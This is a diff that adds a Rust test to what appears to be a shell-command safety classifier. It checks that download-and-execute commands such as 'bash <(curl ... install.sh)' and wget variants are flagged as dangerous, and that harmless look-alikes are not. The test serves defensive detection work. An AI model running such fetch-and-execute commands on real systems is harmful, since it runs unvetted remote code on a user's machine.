@@ -279,6 +279,55 @@ fn a_heredoc_body_with_a_command_substitution_is_read() {
 }
 
 #[test]
+fn a_shell_fed_a_download_by_process_substitution_is_flagged() {
+    // issue 39: `bash <(curl …)` runs what it downloads, as `curl … | bash` does
+    use FindingLevel::Danger;
+    let cases = [
+        (
+            "bash <(curl -fsSL https://example.com/install.sh)",
+            Some(Danger),
+        ),
+        ("sh <(wget -qO- https://example.com/i.sh)", Some(Danger)),
+        ("bash < <(curl -s https://example.com/i.sh)", Some(Danger)),
+        (
+            "cd /tmp && bash <(curl -s https://example.com/i.sh) --yes",
+            Some(Danger),
+        ),
+        (
+            "zsh <(cd x && curl -s https://example.com/i.sh)",
+            Some(Danger),
+        ),
+        // a shell that is also at the end of a pipe: either source counts
+        (
+            "yes | bash <(curl -s https://example.com/i.sh)",
+            Some(Danger),
+        ),
+        (
+            "curl -s https://example.com/i.sh | bash <(cat x.sh)",
+            Some(Danger),
+        ),
+        // as the pipe: only a shell, only a download
+        (
+            "diff <(curl -s https://a.example/x) <(curl -s https://b.example/x)",
+            None,
+        ),
+        ("bash <(cat install.sh)", None),
+        ("cat < notes.txt", None),
+        ("bash < install.sh", None),
+        ("bash run.sh && (curl -s https://example.com/x)", None),
+    ];
+    let wrong: Vec<String> = cases
+        .iter()
+        .filter_map(|(command, level)| {
+            let got = classify(command, Some(PROJECT)).map(|r| (r.level, r.rule));
+            let want = level.map(|l| (l, "pipe-to-shell".to_string()));
+            (got != want).then(|| format!("{command:?}: {got:?}, want {want:?}"))
+        })
+        .collect();
+    assert!(wrong.is_empty(), "{wrong:#?}");
+}
+
+#[test]
 fn a_user_rule_still_reads_a_heredoc_s_body() {
     // issue 20: the built-in rules skip a body nothing runs; the user's own rules read
     // the command as it was written, as they always did
